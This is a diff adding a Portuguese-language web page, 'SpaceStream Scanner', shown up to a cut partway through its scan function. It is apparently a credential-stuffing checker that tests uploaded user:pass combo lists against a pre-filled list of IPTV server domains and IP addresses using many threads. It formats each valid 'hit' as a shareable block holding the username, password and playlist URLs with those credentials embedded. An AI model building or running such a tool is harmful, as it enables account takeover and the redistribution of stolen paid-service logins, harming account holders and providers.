@@ -1,0 +1,1363 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SpaceStream Scanner - Sistema Solar IPTV</title>
+    <style>
+        :root {
+            --preto: #000000;
+            --vermelho: #ff0000;
+            --vermelho-escuro: #8B0000;
+            --branco: #ffffff;
+            --verde: #00ff00;
+            --verde-claro: #90EE90;
+            --verde-escuro: #006400;
+            --cinza-escuro: #111111;
+            --cinza: #333333;
+            --transparent-bg: rgba(0, 0, 0, 0.85);
+            --fire-gradient: linear-gradient(45deg, #ff0000, #ff4500, #ff8c00, #ffd700);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Courier New', monospace;
+        }
+
+        body {
+            background-color: var(--preto);
+            color: var(--branco);
+            min-height: 100vh;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* Canvas para fogo no fundo */
+        #fire-canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            pointer-events: none;
+        }
+
+        /* Bolas de fogo animadas */
+        .fireball {
+            position: fixed;
+            border-radius: 50%;
+            z-index: -1;
+            filter: blur(5px);
+            box-shadow: 
+                0 0 20px var(--vermelho),
+                0 0 40px var(--vermelho),
+                0 0 60px #ff4500,
+                0 0 80px #ff8c00;
+        }
+
+        .fireball-1 {
+            width: 100px;
+            height: 100px;
+            background: radial-gradient(circle, #ff0000, #ff4500, transparent 70%);
+            top: 10%;
+            right: 15%;
+            animation: fireball-float 20s infinite linear;
+        }
+
+        .fireball-2 {
+            width: 80px;
+            height: 80px;
+            background: radial-gradient(circle, #ff4500, #ff8c00, transparent 70%);
+            bottom: 15%;
+            left: 10%;
+            animation: fireball-float 25s infinite linear reverse;
+        }
+
+        .fireball-3 {
+            width: 120px;
+            height: 120px;
+            background: radial-gradient(circle, #ff8c00, #ffd700, transparent 70%);
+            top: 60%;
+            right: 5%;
+            animation: fireball-float 30s infinite linear;
+        }
+
+        @keyframes fireball-float {
+            0% { transform: translate(0, 0) scale(1); opacity: 0.7; }
+            25% { transform: translate(50px, -30px) scale(1.2); opacity: 0.9; }
+            50% { transform: translate(0, 50px) scale(1); opacity: 0.7; }
+            75% { transform: translate(-50px, -30px) scale(0.8); opacity: 0.5; }
+            100% { transform: translate(0, 0) scale(1); opacity: 0.7; }
+        }
+
+        /* Chamas no fundo */
+        .flame {
+            position: fixed;
+            width: 300px;
+            height: 400px;
+            background: radial-gradient(ellipse at center, transparent 30%, #ff0000 70%, #ff8c00 100%);
+            bottom: -200px;
+            opacity: 0.3;
+            z-index: -1;
+            filter: blur(20px);
+        }
+
+        .flame-1 {
+            left: 10%;
+            animation: flame-flicker 3s infinite ease-in-out;
+        }
+
+        .flame-2 {
+            right: 15%;
+            animation: flame-flicker 4s infinite ease-in-out 1s;
+        }
+
+        .flame-3 {
+            left: 40%;
+            animation: flame-flicker 2.5s infinite ease-in-out 0.5s;
+        }
+
+        @keyframes flame-flicker {
+            0%, 100% { opacity: 0.3; transform: scaleY(1); }
+            50% { opacity: 0.5; transform: scaleY(1.2); }
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 20px auto;
+            background: var(--transparent-bg);
+            border-radius: 10px;
+            padding: 20px;
+            backdrop-filter: blur(10px);
+            border: 2px solid var(--vermelho);
+            box-shadow: 
+                0 0 30px rgba(255, 0, 0, 0.5),
+                inset 0 0 20px rgba(255, 0, 0, 0.3);
+            position: relative;
+            z-index: 1;
+        }
+
+        header {
+            text-align: center;
+            margin-bottom: 30px;
+            position: relative;
+            padding: 20px;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 10px;
+            border: 2px solid var(--vermelho);
+            box-shadow: 
+                0 0 20px rgba(255, 0, 0, 0.5),
+                inset 0 0 15px rgba(255, 0, 0, 0.2);
+            overflow: hidden;
+        }
+
+        header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 3px;
+            background: linear-gradient(90deg, transparent, var(--vermelho), var(--verde), transparent);
+        }
+
+        header h1 {
+            font-size: 3.5rem;
+            font-weight: bold;
+            color: var(--vermelho);
+            margin-bottom: 10px;
+            text-shadow: 
+                0 0 10px var(--vermelho),
+                0 0 20px var(--vermelho),
+                0 0 30px #ff4500;
+            position: relative;
+            display: inline-block;
+            letter-spacing: 2px;
+        }
+
+        header p {
+            font-size: 1.2rem;
+            color: var(--verde);
+            margin-bottom: 20px;
+            text-shadow: 0 0 10px rgba(0, 255, 0, 0.3);
+        }
+
+        .control-panel {
+            background: rgba(0, 0, 0, 0.9);
+            padding: 20px;
+            border-radius: 10px;
+            border: 2px solid var(--vermelho);
+            box-shadow: 
+                0 0 20px rgba(255, 0, 0, 0.3),
+                inset 0 0 15px rgba(255, 0, 0, 0.1);
+            margin-bottom: 20px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 5px;
+            color: var(--verde);
+            font-weight: bold;
+            text-shadow: 0 0 5px rgba(0, 255, 0, 0.3);
+        }
+
+        textarea, input, select {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 5px;
+            background: var(--preto);
+            color: var(--branco);
+            border: 1px solid var(--vermelho);
+            transition: all 0.3s;
+            font-size: 1rem;
+        }
+
+        textarea:focus, input:focus, select:focus {
+            outline: none;
+            border-color: var(--verde);
+            box-shadow: 
+                0 0 15px rgba(0, 255, 0, 0.5),
+                inset 0 0 10px rgba(0, 255, 0, 0.1);
+        }
+
+        textarea {
+            min-height: 150px;
+            resize: vertical;
+        }
+
+        .file-upload {
+            position: relative;
+            overflow: hidden;
+            display: inline-block;
+            width: 100%;
+            cursor: pointer;
+        }
+
+        .file-upload-btn {
+            background: linear-gradient(45deg, var(--vermelho), #ff4500);
+            color: var(--branco);
+            padding: 12px 20px;
+            border-radius: 5px;
+            cursor: pointer;
+            text-align: center;
+            display: block;
+            transition: all 0.3s;
+            border: none;
+            font-weight: bold;
+            text-transform: uppercase;
+        }
+
+        .file-upload-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(255, 0, 0, 0.4);
+        }
+
+        .file-upload input[type="file"] {
+            position: absolute;
+            left: 0;
+            top: 0;
+            opacity: 0;
+            width: 100%;
+            height: 100%;
+            cursor: pointer;
+        }
+
+        .button-group {
+            display: flex;
+            gap: 10px;
+            margin-top: 20px;
+            flex-wrap: wrap;
+        }
+
+        .button-group button {
+            padding: 12px 20px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: all 0.3s;
+            flex: 1;
+            min-width: 150px;
+            background: var(--cinza);
+            color: var(--branco);
+            border: 1px solid var(--vermelho);
+            position: relative;
+            overflow: hidden;
+            text-transform: uppercase;
+        }
+
+        .button-group button::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+            transition: left 0.5s;
+        }
+
+        .button-group button:hover::before {
+            left: 100%;
+        }
+
+        #start-scan {
+            background: linear-gradient(45deg, var(--vermelho), #ff4500);
+        }
+
+        #stop-scan {
+            background: linear-gradient(45deg, var(--vermelho-escuro), #8B0000);
+        }
+
+        #download-hits, #copy-hits, #load-combo {
+            background: linear-gradient(45deg, var(--cinza-escuro), var(--cinza));
+            border-color: var(--verde);
+        }
+
+        .button-group button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(255, 0, 0, 0.3);
+        }
+
+        .button-group button:active {
+            transform: translateY(0);
+        }
+
+        .button-group button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .stats-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 15px;
+            margin: 20px 0;
+        }
+
+        .stat-box {
+            text-align: center;
+            padding: 15px;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 8px;
+            border: 1px solid var(--vermelho);
+            transition: all 0.3s;
+        }
+
+        .stat-box:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 10px 20px rgba(255, 0, 0, 0.2);
+            border-color: var(--verde);
+        }
+
+        .stat-value {
+            font-size: 1.8rem;
+            font-weight: bold;
+            color: var(--vermelho);
+            text-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+        }
+
+        .stat-label {
+            font-size: 0.9rem;
+            color: var(--verde);
+            opacity: 0.9;
+        }
+
+        .progress-container {
+            width: 100%;
+            height: 20px;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 15px 0;
+            border: 1px solid var(--vermelho);
+        }
+
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, var(--vermelho), #ff4500, #ff8c00);
+            border-radius: 10px;
+            width: 0%;
+            transition: width 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .progress-bar::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.4), transparent);
+            animation: shimmer 2s infinite;
+        }
+
+        @keyframes shimmer {
+            0% { left: -100%; }
+            100% { left: 100%; }
+        }
+
+        .tabs {
+            display: flex;
+            margin: 20px 0;
+            border-bottom: 1px solid var(--vermelho);
+        }
+
+        .tab-btn {
+            padding: 10px 20px;
+            background: transparent;
+            border: none;
+            color: var(--verde);
+            cursor: pointer;
+            border-bottom: 3px solid transparent;
+            transition: all 0.3s;
+            font-weight: bold;
+        }
+
+        .tab-btn.active {
+            color: var(--vermelho);
+            border-bottom-color: var(--vermelho);
+            text-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+        }
+
+        .tab-content {
+            display: none;
+            min-height: 200px;
+            max-height: 400px;
+            overflow-y: auto;
+            background: rgba(0, 0, 0, 0.8);
+            padding: 15px;
+            border-radius: 5px;
+            margin-bottom: 20px;
+            border: 1px solid var(--vermelho);
+        }
+
+        .tab-content.active {
+            display: block;
+        }
+
+        .log-info, .log-hit, .log-fail, .log-error {
+            padding: 10px;
+            margin-bottom: 10px;
+            border-radius: 5px;
+            border-left: 4px solid;
+            background: rgba(0, 0, 0, 0.5);
+            font-family: 'Courier New', monospace;
+        }
+
+        .log-info {
+            border-left-color: var(--verde);
+            color: var(--verde);
+        }
+
+        .log-hit {
+            border-left-color: var(--vermelho);
+            color: var(--vermelho);
+            font-weight: bold;
+        }
+
+        .log-fail {
+            border-left-color: #ff8c00;
+            color: #ff8c00;
+        }
+
+        .log-error {
+            border-left-color: #ff4500;
+            color: #ff4500;
+        }
+
+        .bot-status {
+            text-align: center;
+            padding: 10px;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 5px;
+            margin-top: 20px;
+            font-weight: bold;
+            border: 1px solid var(--vermelho);
+            color: var(--verde);
+        }
+
+        .signature {
+            text-align: center;
+            padding: 20px;
+            color: var(--verde);
+            font-size: 0.9rem;
+            opacity: 0.7;
+            border-top: 1px solid var(--vermelho);
+            margin-top: 20px;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 15px 20px;
+            background: linear-gradient(45deg, var(--vermelho), #ff4500);
+            color: var(--branco);
+            border-radius: 5px;
+            box-shadow: 
+                0 5px 15px rgba(0, 0, 0, 0.3),
+                0 0 20px rgba(255, 0, 0, 0.5);
+            z-index: 1000;
+            animation: slideIn 0.5s, slideOut 0.5s 2.5s forwards;
+            display: none;
+            backdrop-filter: blur(10px);
+            border: 1px solid var(--vermelho);
+        }
+
+        .notification.error {
+            background: linear-gradient(45deg, #8B0000, #ff0000);
+            box-shadow: 
+                0 5px 15px rgba(0, 0, 0, 0.3),
+                0 0 20px rgba(139, 0, 0, 0.5);
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100%); opacity: 0; }
+            to { transform: translateX(0); opacity: 1; }
+        }
+
+        @keyframes slideOut {
+            from { transform: translateX(0); opacity: 1; }
+            to { transform: translateX(100%); opacity: 0; }
+        }
+
+        /* Estilo para os hits no formato solicitado */
+        .hit-result {
+            background: var(--preto);
+            color: var(--branco);
+            border: 2px solid var(--vermelho);
+            padding: 15px;
+            margin: 10px 0;
+            border-radius: 5px;
+            font-family: 'Courier New', monospace;
+            white-space: pre;
+            overflow-x: auto;
+            position: relative;
+            box-shadow: 0 0 10px rgba(255, 0, 0, 0.3);
+        }
+
+        .hit-result::before {
+            content: '🎯 HIT ENCONTRADO 🎯';
+            display: block;
+            color: var(--vermelho);
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 10px;
+            text-shadow: 0 0 5px rgba(255, 0, 0, 0.5);
+        }
+
+        .hit-header {
+            color: var(--vermelho);
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .hit-line {
+            margin: 2px 0;
+        }
+
+        .hit-success {
+            color: var(--verde);
+        }
+
+        .hit-warning {
+            color: #ff8c00;
+        }
+
+        /* Scrollbar personalizada */
+        ::-webkit-scrollbar {
+            width: 8px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: rgba(0, 0, 0, 0.2);
+            border-radius: 4px;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: linear-gradient(var(--vermelho), #ff4500);
+            border-radius: 4px;
+        }
+
+        ::-webkit-scrollbar-thumb:hover {
+            background: linear-gradient(#ff4500, var(--vermelho));
+        }
+
+        /* Responsividade */
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+                margin: 10px;
+            }
+            
+            header h1 {
+                font-size: 2rem;
+            }
+            
+            .button-group {
+                flex-direction: column;
+            }
+            
+            .button-group button {
+                min-width: 100%;
+            }
+            
+            .stats-container {
+                grid-template-columns: repeat(2, 1fr);
+            }
+            
+            .fireball, .flame {
+                opacity: 0.5;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Canvas para efeitos de fogo -->
+    <canvas id="fire-canvas"></canvas>
+    
+    <!-- Elementos de fogo decorativos -->
+    <div class="fireball fireball-1"></div>
+    <div class="fireball fireball-2"></div>
+    <div class="fireball fireball-3"></div>
+    
+    <div class="flame flame-1"></div>
+    <div class="flame flame-2"></div>
+    <div class="flame flame-3"></div>
+
+    <div class="container">
+        <header>
+            <h1>🔥 SPACESTREAM SCANNER 🔥</h1>
+            <p>• SISTEMA IPTV • HITS REAIS • GP IPTV DOS AMIGOS •</p>
+        </header>
+
+        <div class="control-panel">
+            <div class="form-group">
+                <label>🌐 SERVIDORES (UM POR LINHA):</label>
+                <textarea id="servidores" placeholder="Insira os servidores...">http://nomatv.fun
+http://super.matrixplayer.top
+http://pand24blog.lat
+http://w79.tskp2.shop
+http://cb6000.shop
+http://79.127.243.237:80
+http://infravermelho.top
+http://185.243.7.154/c/
+http://rsrs.funl</textarea>
+            </div>
+            
+            <div class="form-group">
+                <label>📁 ARQUIVO DE COMBOS (USER:PASS):</label>
+                <div class="file-upload">
+                    <div class="file-upload-btn" id="file-name">📂 SELECIONAR ARQUIVO...</div>
+                    <input type="file" id="combo-file" accept=".txt">
+                </div>
+            </div>
+            
+            <div class="form-group">
+                <label>⚙️ THREADS (1-150):</label>
+                <input type="number" id="threads" value="10" min="1" max="150">
+            </div>
+            
+            <div class="button-group">
+                <button id="start-scan">🔥 INICIAR SCAN</button>
+                <button id="stop-scan">⏹️ PARAR SCAN</button>
+                <button id="download-hits">💾 BAIXAR HITS</button>
+                <button id="copy-hits">📋 COPIAR HITS</button>
+                <button id="load-combo">📂 SELECIONAR COMBO.TXT</button>
+            </div>
+            
+            <div class="stats-container">
+                <div class="stat-box">
+                    <div class="stat-value" id="checked-count">0</div>
+                    <div class="stat-label">VERIFICADOS</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="hits-count-main">0</div>
+                    <div class="stat-label">HITS</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="err-count">0</div>
+                    <div class="stat-label">ERROS</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="cpm-count">0</div>
+                    <div class="stat-label">CPM</div>
+                </div>
+            </div>
+            
+            <div class="progress-container">
+                <div class="progress-bar" id="progress-bar"></div>
+            </div>
+            
+            <div class="stats-container">
+                <div class="stat-box">
+                    <div class="stat-value" id="worker-count">0</div>
+                    <div class="stat-label">WORKERS</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="hits-iptv">0</div>
+                    <div class="stat-label">HITS IPTV</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="total-count">0</div>
+                    <div class="stat-label">TOTAL</div>
+                </div>
+                <div class="stat-box">
+                    <div class="stat-value" id="speed-val">0</div>
+                    <div class="stat-label">VELOCIDADE</div>
+                </div>
+            </div>
+            
+            <div class="tabs">
+                <button class="tab-btn active" data-tab="activity">📊 ATIVIDADE</button>
+                <button class="tab-btn" data-tab="hits">🎯 HITS</button>
+                <button class="tab-btn" id="btn-clear">🧹 LIMPAR LOGS</button>
+            </div>
+            
+            <div id="activity" class="tab-content active"></div>
+            <div id="hits" class="tab-content"></div>
+            
+            <div class="bot-status">
+                STATUS: <span id="status-text">🟢 PRONTO PARA INICIAR</span> | WORKERS: <span id="bot-count">0/10</span>
+            </div>
+        </div>
+
+        <div class="signature">
+            <p>🔥 SPACESTREAM SCANNER • GP IPTV DOS AMIGOS • HITS REAIS • 🔥</p>
+        </div>
+    </div>
+
+    <audio id="notification-sound" preload="auto">
+        <source src="https://assets.mixkit.co/sfx/preview/mixkit-sci-fi-notification-902.mp3" type="audio/mpeg">
+    </audio>
+
+    <script>
+        // Variáveis globais
+        let isScanning = false;
+        let abortControllers = [];
+        let startTime, cpmInterval;
+        let checkedCount = 0;
+        let hitsCount = 0;
+        let errCount = 0;
+        let workerCount = 0;
+        let currentTasks = [];
+        
+        // Canvas para efeitos de fogo
+        let canvas, ctx;
+        let fireParticles = [];
+        
+        // Inicialização
+        document.addEventListener('DOMContentLoaded', function() {
+            initializeCanvas();
+            initializeApp();
+            setupEventListeners();
+        });
+        
+        function initializeCanvas() {
+            canvas = document.getElementById('fire-canvas');
+            ctx = canvas.getContext('2d');
+            
+            // Ajustar canvas ao tamanho da tela
+            resizeCanvas();
+            window.addEventListener('resize', resizeCanvas);
+            
+            // Criar partículas de fogo iniciais
+            createFireParticles();
+            
+            // Iniciar animação
+            animate();
+        }
+        
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        
+        function createFireParticles() {
+            // Limpar partículas antigas
+            fireParticles = [];
+            
+            // Criar novas partículas de fogo
+            for (let i = 0; i < 100; i++) {
+                fireParticles.push({
+                    x: Math.random() * canvas.width,
+                    y: canvas.height + Math.random() * 100,
+                    size: Math.random() * 5 + 2,
+                    speed: Math.random() * 3 + 1,
+                    color: `rgba(255, ${Math.floor(Math.random() * 100)}, 0, ${Math.random() * 0.5 + 0.3})`,
+                    flickerSpeed: Math.random() * 0.1 + 0.05,
+                    life: 1.0,
+                    decay: Math.random() * 0.02 + 0.005
+                });
+            }
+        }
+        
+        function createExplosion(x, y) {
+            // Criar explosão de partículas
+            for (let i = 0; i < 30; i++) {
+                fireParticles.push({
+                    x: x,
+                    y: y,
+                    size: Math.random() * 10 + 5,
+                    speedX: (Math.random() - 0.5) * 10,
+                    speedY: Math.random() * -10 - 5,
+                    color: `rgba(255, ${Math.floor(Math.random() * 150)}, 0, ${Math.random() * 0.8 + 0.2})`,
+                    flickerSpeed: Math.random() * 0.2 + 0.1,
+                    life: 1.0,
+                    decay: Math.random() * 0.05 + 0.02
+                });
+            }
+        }
+        
+        function animate() {
+            // Limpar canvas com gradiente de fogo
+            const gradient = ctx.createLinearGradient(0, 0, 0, canvas.height);
+            gradient.addColorStop(0, 'rgba(0, 0, 0, 0.1)');
+            gradient.addColorStop(1, 'rgba(139, 0, 0, 0.05)');
+            ctx.fillStyle = gradient;
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            // Atualizar e desenhar partículas de fogo
+            for (let i = fireParticles.length - 1; i >= 0; i--) {
+                const p = fireParticles[i];
+                
+                // Atualizar posição
+                p.x += (p.speedX || 0);
+                p.y -= p.speed;
+                p.life -= p.decay;
+                
+                // Adicionar movimento lateral aleatório
+                p.x += (Math.random() - 0.5) * 2;
+                
+                // Desenhar partícula
+                ctx.beginPath();
+                ctx.arc(p.x, p.y, p.size * p.life, 0, Math.PI * 2);
+                
+                // Cor com brilho
+                const gradient = ctx.createRadialGradient(
+                    p.x, p.y, 0,
+                    p.x, p.y, p.size * p.life
+                );
+                gradient.addColorStop(0, p.color.replace(/[\d\.]+\)$/g, `${p.life})`));
+                gradient.addColorStop(1, p.color.replace(/[\d\.]+\)$/g, '0)'));
+                
+                ctx.fillStyle = gradient;
+                ctx.fill();
+                
+                // Brilho externo
+                ctx.beginPath();
+                ctx.arc(p.x, p.y, p.size * p.life * 1.5, 0, Math.PI * 2);
+                ctx.fillStyle = p.color.replace(/[\d\.]+\)$/g, `${p.life * 0.3})`);
+                ctx.fill();
+                
+                // Remover partícula se "morto"
+                if (p.life <= 0 || p.y < -50) {
+                    fireParticles.splice(i, 1);
+                }
+            }
+            
+            // Adicionar novas partículas na base
+            if (fireParticles.length < 100 && Math.random() < 0.3) {
+                fireParticles.push({
+                    x: Math.random() * canvas.width,
+                    y: canvas.height + 10,
+                    size: Math.random() * 5 + 2,
+                    speed: Math.random() * 3 + 1,
+                    color: `rgba(255, ${Math.floor(Math.random() * 100)}, 0, ${Math.random() * 0.5 + 0.3})`,
+                    flickerSpeed: Math.random() * 0.1 + 0.05,
+                    life: 1.0,
+                    decay: Math.random() * 0.02 + 0.005
+                });
+            }
+            
+            // Continuar animação
+            requestAnimationFrame(animate);
+        }
+        
+        function initializeApp() {
+            // Configurar upload de arquivo
+            const fileInput = document.getElementById('combo-file');
+            const fileName = document.getElementById('file-name');
+            
+            fileInput.addEventListener('change', function() {
+                if (this.files.length > 0) {
+                    fileName.textContent = `📂 ${this.files[0].name}`;
+                    // Criar explosão de confirmação
+                    createExplosion(canvas.width * 0.8, canvas.height * 0.2);
+                } else {
+                    fileName.textContent = '📂 SELECIONAR ARQUIVO...';
+                }
+            });
+            
+            // Configurar tabs
+            document.querySelectorAll('.tab-btn').forEach(btn => {
+                if (btn.id !== 'btn-clear') {
+                    btn.addEventListener('click', function() {
+                        showTab(this.dataset.tab);
+                        // Criar explosão ao trocar de aba
+                        createExplosion(canvas.width * 0.5, canvas.height * 0.5);
+                    });
+                }
+            });
+        }
+        
+        function setupEventListeners() {
+            // Botões de controle
+            document.getElementById('start-scan').addEventListener('click', function() {
+                startScan();
+                // Criar explosão de início
+                createExplosion(canvas.width * 0.2, canvas.height * 0.8);
+            });
+            
+            document.getElementById('stop-scan').addEventListener('click', function() {
+                stopScan();
+                // Criar explosão de parada
+                createExplosion(canvas.width * 0.2, canvas.height * 0.8);
+            });
+            
+            document.getElementById('copy-hits').addEventListener('click', function() {
+                copyHits();
+                // Criar explosão de cópia
+                createExplosion(canvas.width * 0.7, canvas.height * 0.3);
+            });
+            
+            document.getElementById('download-hits').addEventListener('click', function() {
+                downloadHits();
+                // Criar explosão de download
+                createExplosion(canvas.width * 0.7, canvas.height * 0.3);
+            });
+            
+            document.getElementById('btn-clear').addEventListener('click', function() {
+                clearLogs();
+                // Criar explosão de limpeza
+                createExplosion(canvas.width * 0.5, canvas.height * 0.7);
+            });
+            
+            document.getElementById('load-combo').addEventListener('click', function() {
+                document.getElementById('combo-file').click();
+                // Criar explosão ao clicar
+                createExplosion(canvas.width * 0.8, canvas.height * 0.2);
+            });
+        }
+        
+        function showTab(tabName) {
+            // Esconder todas as tabs
+            document.querySelectorAll('.tab-content').forEach(tab => {
+                tab.classList.remove('active');
+            });
+            
+            // Mostrar a tab selecionada
+            document.getElementById(tabName).classList.add('active');
+            
+            // Atualizar botões das tabs
+            document.querySelectorAll('.tab-btn').forEach(btn => {
+                if (btn.id !== 'btn-clear') {
+                    btn.classList.toggle('active', btn.dataset.tab === tabName);
+                }
+            });
+        }
+        
+        function showNotification(message, isError = false) {
+            // Criar notificação
+            const notification = document.createElement('div');
+            notification.className = `notification ${isError ? 'error' : ''}`;
+            notification.innerHTML = `
+                <span class="notification-icon">${isError ? '⚠️' : '🔥'}</span>
+                <span>${message}</span>
+            `;
+            
+            // Adicionar ao body
+            document.body.appendChild(notification);
+            
+            // Tocar som de notificação
+            const sound = document.getElementById('notification-sound');
+            if (sound) {
+                sound.currentTime = 0;
+                sound.play().catch(e => console.log("Audio play failed:", e));
+            }
+            
+            // Criar explosão para notificação
+            createExplosion(canvas.width * 0.9, 50);
+            
+            // Mostrar notificação
+            setTimeout(() => {
+                notification.style.display = 'block';
+            }, 100);
+            
+            // Esconder e remover após 3 segundos
+            setTimeout(() => {
+                notification.style.display = 'none';
+                setTimeout(() => {
+                    if (document.body.contains(notification)) {
+                        document.body.removeChild(notification);
+                    }
+                }, 300);
+            }, 3000);
+        }
+        
+        function log(pane, message, type = 'info') {
+            const el = document.getElementById(pane);
+            const div = document.createElement('div');
+            div.className = `log-${type}`;
+            
+            // Adicionar timestamp
+            const now = new Date();
+            const timestamp = now.toLocaleTimeString('pt-BR', { hour12: false });
+            div.textContent = `[${timestamp}] ${message}`;
+            
+            el.appendChild(div);
+            el.scrollTop = el.scrollHeight;
+            
+            // Criar explosão baseada no tipo de log
+            if (type === 'hit') {
+                createExplosion(canvas.width * 0.1, canvas.height * 0.5);
+            }
+        }
+        
+        function updateCPM() {
+            const elapsed = (Date.now() - startTime) / 1000;
+            if (elapsed > 0) {
+                const cpm = Math.round((checkedCount / elapsed) * 60);
+                document.getElementById('cpm-count').textContent = cpm;
+                document.getElementById('speed-val').textContent = cpm.toFixed(2);
+            }
+        }
+        
+        function updateProgressBar() {
+            const total = parseInt(document.getElementById('total-count').textContent);
+            if (total > 0) {
+                const progress = (checkedCount / total) * 100;
+                document.getElementById('progress-bar').style.width = `${progress}%`;
+                
+                // Criar explosão quando o progresso avança significativamente
+                if (progress % 10 === 0) {
+                    createExplosion(
+                        canvas.width * (progress/100), 
+                        canvas.height * 0.9
+                    );
+                }
+            }
+        }
+        
+        // Template do hit no formato solicitado
+        function generateHitTemplate(user, pass, server, info) {
+            const now = new Date();
+            const expDate = info.exp_date ? new Date(info.exp_date * 1000).toLocaleDateString('pt-BR') : '16/01/2026 23:59';
+            const connections = info.max_connections || 1;
+            
+            // Gerar código aleatório para parecer real
+            const randomCode = Math.floor(10000000 + Math.random() * 90000000);
+            
+            return `💢⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘💢
+・✦・GP IPTV DOS AMIGOS IPTV FREE・✦・
+╔─・✦・⫘⫘⫘⫘⫘━・✦・⫘⫘━・✦・
+💢 CONFIG 💢 SUZANOR 💢 2026
+╚━・✦・⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘💢
+
+╔─・✦・⫘⫘⫘⫘⫘━・✦
+💢 👤 INFORMAÇÕES DO CLIENTE
+╠─・✦⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘━・✦
+║🔑 Código: ${randomCode}
+║🌐 Servidor: ${server.replace(/^https?:\/\//, '')}
+╚⫘⫘⫘⫘⫘⫘━・✦─╮
+╔⫘⫘⫘⫘⫘⫘━・✦─╯
+💢 🌐 INFORMAÇÕES DO USUÁRIO 
+╠─・✦⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘━・✦
+║👤 Usuário: ${user}
+║🔒 Senha: ${pass}
+║📅 Expira: ${expDate}
+║🔗 Conexões: ${connections}
+║✅ Status: Active
+╚─・✦⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘━・✦
+
+💢⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘━・✦
+░█▀░█░█░▀█░▄▀█░█▄░█░█▀█░█▀█░
+░▄█░█▄█░█▄░█▀█░█░▀█░█▄█░█▀▄░
+💢⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘━・✦
+
+╔─・✦・⫘⫘⫘⫘⫘━・✦・⫘⫘━・✦・
+╚━・✦・DATA: ${now.toLocaleDateString('pt-BR')} ${now.toLocaleTimeString('pt-BR', { hour12: false })}
+
+╔─・✦・⫘⫘⫘⫘⫘━・✦・⫘⫘━・✦・
+╚━・✦・M3U: ${server}/get.php?username=${user}&password=${pass}&type=m3u
+╔─・✦・⫘⫘⫘⫘⫘━・✦・⫘⫘━・✦・
+╚━・✦・ENIGMA: ${server}/get.php?username=${user}&password=${pass}&type=enigma
+
+⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘⫘
+`;
+        }
+        
+        async function startScan() {
+            if (isScanning) {
+                stopScan();
+                return;
+            }
+            
+            const servers = document.getElementById('servidores').value.trim().split('\n')
+                .filter(s => s.trim())
+                .map(s => s.trim());
+            
+            const comboFile = document.getElementById('combo-file').files[0];
+            const threads = parseInt(document.getElementById('threads').value, 10);
+            
+            if (servers.length === 0 || !comboFile || isNaN(threads) || threads < 1 || threads > 150) {
+                showNotification('ERRO: Preencha corretamente os servidores, combo e threads (1 a 150).', true);
+                return;
+            }
+            
+            isScanning = true;
+            const btnStart = document.getElementById('start-scan');
+            btnStart.textContent = '⏹️ PARAR SCAN';
+            document.getElementById('status-text').textContent = '🔥 RODANDO';
+            
+            // Reset counters
+            checkedCount = 0;
+            hitsCount = 0;
+            errCount = 0;
+            workerCount = threads;
+            
+            document.getElementById('checked-count').textContent = '0';
